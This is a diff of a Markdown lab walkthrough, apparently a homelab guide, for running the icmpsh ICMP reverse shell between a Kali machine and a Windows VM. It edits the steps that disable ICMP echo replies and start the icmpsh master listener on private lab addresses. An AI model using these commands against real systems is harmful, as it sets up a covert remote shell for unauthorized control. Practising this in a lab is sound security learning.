@@ -549,9 +549,16 @@ sudo apt install -y python3-impacket
 ```
 sudo sysctl -w net.ipv4.icmp_echo_ignore_all=1
 ```
+* Output Screenshot:
+<img width="673" height="120" alt="image" src="https://github.com/user-attachments/assets/4a3f50cf-f4e8-48ba-b7b6-efde53910f11" />
+
 
 7. Start the master. The syntax is the source IP (my Kali IP) followed by the destination IP (my Windows VM IP):
-* Command:
+* Commands:
+```
+cd ~/icmpsh
+```
+
 ```
 sudo python3 icmpsh_m.py 10.0.17.25 10.0.17.50
 ```
